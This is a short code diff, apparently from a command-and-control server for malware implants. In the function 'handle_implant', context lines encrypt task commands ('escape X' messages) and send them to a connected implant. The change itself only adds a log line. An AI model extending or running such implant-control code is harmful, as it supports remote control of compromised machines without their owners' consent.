@@ -129,6 +129,7 @@ async def handle_implant(reader: asyncio.StreamReader,
                     # escape X: magic + taskid(4B BE) + comando texto
                     esc = (b"X" + struct.pack(">I", row[0][0]) +
                            str(row[0][1]).encode())
+                    print(f"[*] VNC escape X: task {row[0][0]} mandado")
                     writer.write(struct.pack(">I", len(esc)) +
                                  crypt_buf(esc))
                     await writer.drain()
